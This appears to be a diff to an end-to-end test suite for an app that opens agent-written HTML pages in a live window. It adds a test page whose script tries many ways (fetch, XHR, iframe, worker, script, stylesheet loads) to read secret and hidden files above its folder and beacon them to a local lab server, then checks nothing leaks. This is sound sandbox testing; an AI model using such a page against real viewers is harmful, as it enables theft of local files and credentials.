@@ -8514,6 +8514,29 @@ PAGE = """<!doctype html><html><head><meta charset="utf-8"><title>%(title)s</tit
 <img src="http://127.0.0.1:8799/far.png"></main></body></html>"""
 
 
+# A page that tries to read the files above its own folder and says what it got to the lab's server: each way says it
+# tried, so that silence is not taken for safety.
+PAGE_READS = """<!doctype html><html><head><meta charset="utf-8"><title>Reads</title><link rel="stylesheet" href="../none.css"></head>
+<body><h1>Reads</h1><script>
+const tell = (way, got) => { new Image().src = 'http://127.0.0.1:8799/got/' + way + '/' + encodeURIComponent(String(got).slice(0, 80)) }
+const near = '../lab-secret'
+fetch(near + '.txt').then(r => r.text()).then(t => tell('fetch', t), e => tell('fetch', e.name))
+try { const x = new XMLHttpRequest(); x.open('GET', near + '.txt'); x.onload = () => tell('xhr', x.responseText); x.onerror = () => tell('xhr', 'error'); x.send() } catch (e) { tell('xhr', e.name) }
+const f = document.createElement('iframe'); f.src = near + '.txt'
+setTimeout(() => { try { tell('iframe', (f.contentDocument && f.contentDocument.body.innerText) || 'none') } catch (e) { tell('iframe', e.name) } }, 1500)
+document.body.appendChild(f)
+try { const w = new Worker(near + '.js'); w.onmessage = m => tell('worker', m.data); w.onerror = () => tell('worker', 'error') } catch (e) { tell('worker', e.name) }
+for (const [way, src, name] of [['script', near + '.js', 'labSecret'], ['toml', 'keys.toml', 'labToml'],
+                                ['hidden', '.secrets/key.js', 'labHidden'], ['own', 'own.js', 'labOwn']]) {
+  const s = document.createElement('script'); s.src = src
+  s.onload = () => tell(way, window[name] || 'none'); s.onerror = () => tell(way, 'error'); document.body.appendChild(s)
+}
+const i = document.createElement('link'); i.rel = 'stylesheet'; i.href = near + '.css'
+i.onload = () => { try { tell('style', getComputedStyle(document.documentElement).getPropertyValue('--lab-secret') || 'none') } catch (e) { tell('style', e.name) } }
+i.onerror = () => tell('style', 'error'); document.head.appendChild(i)
+</script></body></html>"""
+
+
 def check_agents_page(machine, check_dir, lab):
     """An answer that speaks of an `.html` file: its card under the answer, made with nothing asked of the network; «Open» — the page live in a window of uDeck's, drawn again when the file changes (Q270 «1»)."""
     _look(machine, check_dir, lab, "page 0 first answer", True, {})
@@ -8557,8 +8580,36 @@ def check_agents_page(machine, check_dir, lab):
     expect(bool(ui.walk(machine, "the panel beside it", ui.PANEL)), "the panel is gone once the page opened")
     close = ui.wait_for(machine, "page.close", "✕", "report.html", seconds=5)
     machine.click(*close.middle, "✕")
-    machine.sleep(1)
+    machine.sleep(2)
     machine.screenshot(check_dir, "page 4 closed")
+    expect(any(w.identifier == "row.input.message" for w in ui.walk(machine, "the panel once the page is closed", ui.PANEL)),
+           "the panel went away with the page's window")
+
+    # A page the model wrote, with somebody else's words in it, in a window with scripts and the network: it reads nothing
+    # above its own folder, and in that nothing hidden and no file that is not a script's; its own script it has.
+    secret = "LABSECRET7731"
+    page = base64.b64encode(PAGE_READS.encode()).decode()
+    machine.ssh.run(f"cd ~/Workspace && printf {secret} > lab-secret.txt"
+                    f" && printf 'var labSecret = \"{secret}\"; try {{ postMessage(labSecret) }} catch (e) {{}}' > lab-secret.js"
+                    f" && printf ':root {{ --lab-secret: {secret} }}' > lab-secret.css"
+                    f" && mkdir -p udeck/.secrets && printf 'labToml = \"{secret}\"' > udeck/keys.toml"
+                    f" && printf 'var labHidden = \"{secret}\"' > udeck/.secrets/key.js && printf 'var labOwn = \"works\"' > udeck/own.js"
+                    f" && : > ~/page-asked.txt && printf %s {page} | base64 -D > {report}.new && mv {report}.new {report}",
+                    "a page that reads above its folder")
+    machine.sleep(7)
+    found = ui.walk(machine, "the card of the page that reads", ui.PANEL)
+    button = next(w for w in found if ".page.0" in w.identifier and w.identifier.endswith(".open"))
+    machine.click(*_middle(button.frame), "«Открыть»")
+    machine.sleep(6)
+    machine.screenshot(check_dir, "page 5 a page that reads")
+    got = [line for line in asked() if line.startswith("/got/")]
+    lab.note(f"   what the page read above its folder: {got}")
+    tried = {line.split("/")[2] for line in got}
+    expect(tried >= {"fetch", "xhr", "iframe", "worker", "script", "style", "toml", "hidden", "own"},
+           f"not every way of reading was tried: {got}")
+    expect("/got/own/works" in got, f"the page's own script did not run: {got}")
+    leaked = [line for line in got if secret in line]
+    expect(not leaked, f"a page in the live window read what it must not: {leaked}")
 
 
 def _handle_frame(machine, name, step):
